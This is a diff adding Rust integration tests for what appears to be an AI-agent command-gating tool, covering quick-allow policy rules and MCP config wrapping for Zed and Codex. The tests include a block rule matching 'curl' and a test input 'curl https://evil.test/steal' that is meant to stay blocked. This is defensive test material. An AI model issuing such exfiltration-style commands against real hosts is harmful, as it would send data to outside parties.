@@ -1253,3 +1253,216 @@ fn doctor_fix_upgrades_hooks_wraps_mcp_is_idempotent_and_respects_os_lock() {
 
     let _ = fs::remove_dir_all(&dir);
 }
+
+#[test]
+fn allow_cli_prepends_first_match_rule_and_respects_os_lock() {
+    let dir = temp_dir("quick-allow");
+    let pol = dir.join("policy.yaml");
+    let audit_file = dir.join("audit.jsonl");
+    fs::write(
+        &pol,
+        format!(
+            "# keep my comment\nversion: 1\nmode: enforce\naudit:\n  path: {}\nrules:\n  - name: block-curl\n    pattern: '(?i)\\bcurl\\b'\n    action: block\n    reason: no curl\n",
+            audit_file.to_string_lossy().replace('\\', "/")
+        ),
+    )
+    .unwrap();
+
+    // Initially blocked.
+    let before = Command::new(bin())
+        .args([
+            "--policy",
+            pol.to_str().unwrap(),
+            "eval",
+            "--tool",
+            "Bash",
+            "curl https://internal.local/health",
+        ])
+        .output()
+        .unwrap();
+    assert_eq!(before.status.code(), Some(2));
+
+    // Invalid regex must fail closed without touching the policy.
+    let bad_re = Command::new(bin())
+        .args([
+            "--policy",
+            pol.to_str().unwrap(),
+            "allow",
+            "--pattern",
+            "[unclosed",
+        ])
+        .output()
+        .unwrap();
+    assert!(!bad_re.status.success());
+
+    // Prepend exact command allow rule scoped to Bash.
+    let ok = Command::new(bin())
+        .args([
+            "--policy",
+            pol.to_str().unwrap(),
+            "allow",
+            "--tool",
+            "Bash",
+            "--command",
+            "curl https://internal.local/health",
+            "--reason",
+            "healthcheck allowed",
+        ])
+        .output()
+        .unwrap();
+    assert!(
+        ok.status.success(),
+        "stderr: {}",
+        String::from_utf8_lossy(&ok.stderr)
+    );
+    let updated_yaml = fs::read_to_string(&pol).unwrap();
+    assert!(
+        updated_yaml.contains("# keep my comment"),
+        "existing comments must be preserved: {updated_yaml}"
+    );
+
+    // Exact command is now allowed, while other curl URLs remain blocked.
+    let after = Command::new(bin())
+        .args([
+            "--policy",
+            pol.to_str().unwrap(),
+            "eval",
+            "--tool",
+            "Bash",
+            "curl https://internal.local/health",
+        ])
+        .output()
+        .unwrap();
+    assert_eq!(after.status.code(), Some(0));
+
+    let still_blocked = Command::new(bin())
+        .args([
+            "--policy",
+            pol.to_str().unwrap(),
+            "eval",
+            "--tool",
+            "Bash",
+            "curl https://evil.test/steal",
+        ])
+        .output()
+        .unwrap();
+    assert_eq!(still_blocked.status.code(), Some(2));
+
+    // OS-locked policy must refuse quick-allow cleanly.
+    let mut ro = fs::metadata(&pol).unwrap().permissions();
+    ro.set_readonly(true);
+    fs::set_permissions(&pol, ro).unwrap();
+
+    let locked_err = Command::new(bin())
+        .args([
+            "--policy",
+            pol.to_str().unwrap(),
+            "allow",
+            "--command",
+            "curl https://another.test",
+        ])
+        .output()
+        .unwrap();
+    assert!(!locked_err.status.success());
+    assert!(
+        String::from_utf8_lossy(&locked_err.stderr).contains("OS-locked"),
+        "stderr: {}",
+        String::from_utf8_lossy(&locked_err.stderr)
+    );
+
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        fs::set_permissions(&pol, fs::Permissions::from_mode(0o644)).unwrap();
+    }
+    #[cfg(not(unix))]
+    {
+        let mut rw = fs::metadata(&pol).unwrap().permissions();
+        rw.set_readonly(false);
+        fs::set_permissions(&pol, rw).unwrap();
+    }
+    let _ = fs::remove_dir_all(&dir);
+}
+
+#[test]
+fn mcp_wrap_discovers_and_roundtrips_zed_jsonc_and_codex_toml() {
+    let dir = temp_dir("mcp-zed-codex");
+    let home = dir.join("home");
+    let zed_dir = home.join(".config").join("zed");
+    let codex_dir = home.join(".codex");
+    fs::create_dir_all(&zed_dir).unwrap();
+    fs::create_dir_all(&codex_dir).unwrap();
+
+    let pol = dir.join("policy.yaml");
+    fs::write(&pol, "version: 1\nmode: enforce\nrules: []\n").unwrap();
+
+    let zed_cfg = zed_dir.join("settings.json");
+    fs::write(
+        &zed_cfg,
+        r#"{
+  // Zed JSONC settings
+  "theme": "One Dark",
+  "context_servers": {
+    "fs": {
+      "command": {
+        "path": "npx",
+        "args": ["-y", "@modelcontextprotocol/server-filesystem", "/tmp"],
+      },
+    },
+  },
+}
+"#,
+    )
+    .unwrap();
+
+    let codex_cfg = codex_dir.join("config.toml");
+    fs::write(
+        &codex_cfg,
+        "# Codex config\n[mcp_servers.fs]\ncommand = \"npx\"\nargs = [\"-y\", \"@modelcontextprotocol/server-filesystem\", \"/tmp\"]\n",
+    )
+    .unwrap();
+
+    let wrap_out = Command::new(bin())
+        .current_dir(&dir)
+        .env("HOME", &home)
+        .env("USERPROFILE", &home)
+        .args(["--policy", pol.to_str().unwrap(), "mcp-wrap"])
+        .output()
+        .unwrap();
+    assert!(
+        wrap_out.status.success(),
+        "stderr: {}",
+        String::from_utf8_lossy(&wrap_out.stderr)
+    );
+    let zed_wrapped = fs::read_to_string(&zed_cfg).unwrap();
+    assert!(zed_wrapped.contains("mcp-proxy"), "zed: {zed_wrapped}");
+    assert!(zed_dir.join("settings.json.agent-gate.bak").exists());
+
+    let codex_wrapped = fs::read_to_string(&codex_cfg).unwrap();
+    assert!(
+        codex_wrapped.contains("mcp-proxy"),
+        "codex: {codex_wrapped}"
+    );
+    assert!(codex_dir.join("config.toml.agent-gate.bak").exists());
+
+    let undo_out = Command::new(bin())
+        .current_dir(&dir)
+        .env("HOME", &home)
+        .env("USERPROFILE", &home)
+        .args(["--policy", pol.to_str().unwrap(), "mcp-wrap", "--undo"])
+        .output()
+        .unwrap();
+    assert!(undo_out.status.success());
+    let zed_restored = fs::read_to_string(&zed_cfg).unwrap();
+    assert!(!zed_restored.contains("mcp-proxy"), "zed: {zed_restored}");
+    assert!(zed_restored.contains("\"path\": \"npx\""));
+
+    let codex_restored = fs::read_to_string(&codex_cfg).unwrap();
+    assert!(
+        !codex_restored.contains("mcp-proxy"),
+        "codex: {codex_restored}"
+    );
+    assert!(codex_restored.contains("command = \"npx\""));
+
+    let _ = fs::remove_dir_all(&dir);
+}
